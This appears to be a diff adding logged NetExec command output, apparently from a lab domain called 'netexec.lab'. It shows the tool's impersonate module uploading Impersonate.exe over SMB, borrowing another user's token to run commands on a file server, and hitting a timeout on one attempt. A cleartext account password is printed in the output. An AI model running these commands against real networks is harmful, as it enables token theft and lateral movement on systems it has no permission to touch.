@@ -1,0 +1,16 @@
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate -o TOKEN=7 EXEC=whoami
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+IMPERSONATE              10.1.131.22     445    FS01             [*] Uploading Impersonate.exe
+IMPERSONATE              10.1.131.22     445    FS01             [+] Impersonate binary successfully uploaded
+IMPERSONATE              10.1.131.22     445    FS01             [*] Executing whoami as NETEXEC/johna
+IMPERSONATE              10.1.131.22     445    FS01             netexec\johna
+IMPERSONATE              10.1.131.22     445    FS01             [+] Impersonate binary successfully deleted
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate -o TOKEN=7 EXEC="hostname"
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+IMPERSONATE              10.1.131.22     445    FS01             [*] Uploading Impersonate.exe
+IMPERSONATE              10.1.131.22     445    FS01             [-] Error writing file to share \Windows\Temp\: The NETBIOS connection with the remote host timed out.
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate -o TOKEN=7 EXEC="whoami /groups"
